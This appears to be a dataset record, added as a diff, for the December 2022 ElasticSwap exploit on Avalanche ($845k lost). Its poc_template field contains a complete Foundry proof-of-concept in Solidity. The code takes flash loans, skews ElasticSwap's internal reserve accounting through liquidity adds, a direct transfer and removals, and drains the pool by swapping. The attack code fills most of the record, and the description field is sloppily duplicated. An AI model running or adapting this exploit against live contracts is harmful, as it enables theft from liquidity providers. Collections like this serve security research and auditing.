@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221213_elasticswap",
+  "slug": "elasticswap_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "- ElasticSwap",
+  "attack_date": "2022-12-13",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- ElasticSwap - Business Logic Flaw - Lost: $845k - Lost: $845k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://quillaudits.medium.com/decoding-elastic-swaps-850k-exploit-quillaudits-9ceb7fcd8d1a\n// @Tx\n// https://etherscan.io/tx/0xb36486f032a450782d5d2fac118ea90a6d3b08cac3409d949c59b43bcd6dbb8f\n\ninterface ELPExchange is IERC20 {\n    struct InternalBalances {\n        // x*y=k - we track these internally to compare to actual balances of the ERC20's\n        // in order to calculate the \"decay\" or the amount of balances that are not\n        // participating in the pricing curve and adding additional liquidity to swap.\n        uint256 baseTokenReserveQty; // x\n        uint256 quoteTokenReserveQty; // y\n        uint256 kLast; // as of the last add / rem liquidity event\n    }\n\n    function internalBalances() external view returns (InternalBalances memory);\n    function addLiquidity(\n        uint256 _baseTokenQtyDesired,\n        uint256 _quoteTokenQtyDesired,\n        uint256 _baseTokenQtyMin,\n        uint256 _quoteTokenQtyMin,\n        address _liquidityTokenRecipient,\n        uint256 _expirationTimestamp\n    ) external;\n    function removeLiquidity(\n        uint256 _liquidityTokenQty,\n        uint256 _baseTokenQtyMin,\n        uint256 _quoteTokenQtyMin,\n        address _tokenRecipient,\n        uint256 _expirationTimestamp\n    ) external;\n    function swapQuoteTokenForBaseToken(\n        uint256 _quoteTokenQty,\n        uint256 _minBaseTokenQty,\n        uint256 _expirationTimestamp\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 TIC = IERC20(0x75739a693459f33B1FBcC02099eea3eBCF150cBe);\n    IERC20 USDC_E = IERC20(0xA7D7079b0FEaD91F3e65f86E8915Cb59c1a4C664);\n    Uni_Pair_V2 SPair = Uni_Pair_V2(0x4CF9dC05c715812FeAD782DC98de0168029e05C8);\n    Uni_Pair_V2 JPair = Uni_Pair_V2(0xA389f9430876455C36478DeEa9769B7Ca4E3DDB1);\n    ELPExchange ELP = ELPExchange(0x4ae1Da57f2d6b2E9a23d07e264Aa2B3bBCaeD19A);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"avalanche\", 23_563_709);\n    }\n\n    function testExploit() public {\n        TIC.approve(address(ELP), type(uint256).max);\n        USDC_E.approve(address(ELP), type(uint256).max);\n        ELP.approve(address(ELP), type(uint256).max);\n        SPair.swap(51_112 * 1e18, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"Attacker USDC.E balance after exploit\", USDC_E.balanceOf(address(this)), USDC_E.decimals()\n        );\n        emit log_named_decimal_uint(\"Attacker TIC balance after exploit\", TIC.balanceOf(address(this)), TIC.decimals());\n    }\n\n    function uniswapV2Call(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        JPair.swap(766_685 * 1e6, 0, address(this), new bytes(1));\n        TIC.transfer(address(SPair), 51_624 * 1e18);\n    }\n\n    function joeCall(address _sender, uint256 _amount0, uint256 _amount1, bytes calldata _data) external {\n        uint256 TICAmount = TIC.balanceOf(address(ELP));\n        uint256 USDC_EAmount = USDC_E.balanceOf(address(ELP));\n        uint256 _expirationTimestamp = 1_000_000_000_000;\n        ELP.addLiquidity(1e9, 0, 0, 0, address(this), _expirationTimestamp);\n        ELP.addLiquidity(TICAmount, USDC_EAmount, 0, 0, address(this), _expirationTimestamp);\n        USDC_E.transfer(address(ELP), USDC_E.balanceOf(address(ELP)));\n        ELP.removeLiquidity(ELP.balanceOf(address(this)), 1, 1, address(this), _expirationTimestamp);\n        // USDC.E swap to TIC\n        ELPExchange.InternalBalances memory InternalBalance = ELP.internalBalances();\n        uint256 USDC_EReserve = InternalBalance.quoteTokenReserveQty;\n        ELP.swapQuoteTokenForBaseToken(USDC_EReserve * 100, 1, _expirationTimestamp);\n        TICAmount = TIC.balanceOf(address(this));\n        USDC_EAmount = USDC_E.balanceOf(address(this));\n        // TIC swap to USDC.e\n        ELP.addLiquidity(TICAmount, USDC_EAmount, 0, 0, address(this), _expirationTimestamp);\n        ELP.removeLiquidity(ELP.balanceOf(address(this)), 1, 1, address(this), _expirationTimestamp);\n        USDC_E.transfer(address(JPair), 774_353 * 1e6);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-12/ElasticSwap_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$845k"
+  }
+}
